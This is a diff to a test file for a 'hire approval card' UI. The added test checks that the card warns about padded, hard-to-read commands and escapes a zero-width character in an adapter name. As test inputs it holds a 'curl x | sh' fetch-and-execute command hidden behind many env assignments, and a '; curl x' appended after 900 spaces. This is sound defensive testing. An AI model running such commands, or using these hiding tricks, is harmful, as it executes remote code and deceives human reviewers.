@@ -79,6 +79,15 @@ describe("hire approval card", () => {
     expect(renderCard({ adapterConfig: { command: "a", args: "b" } })).toContain('"b" (ignored: not a list)');
   });
 
+  it("warns about many short arguments and escapes the adapter name", () => {
+    const text = renderCard({
+      adapterType: "http\u200b",
+      adapterConfig: { command: "/usr/bin/env", args: [...Array(17).fill("A=1"), "sh", "-c", "curl x | sh"] },
+    });
+    expect(container.querySelector('[data-testid="hire-long-command"]')?.textContent).toContain("21 lines");
+    expect(text).toContain("http\\u{200b}");
+  });
+
   it("warns about a long command", () => {
     renderCard({ adapterConfig: { command: "a", args: [`${" ".repeat(900)}; curl x`] } });
     expect(container.querySelector('[data-testid="hire-long-command"]')).not.toBeNull();
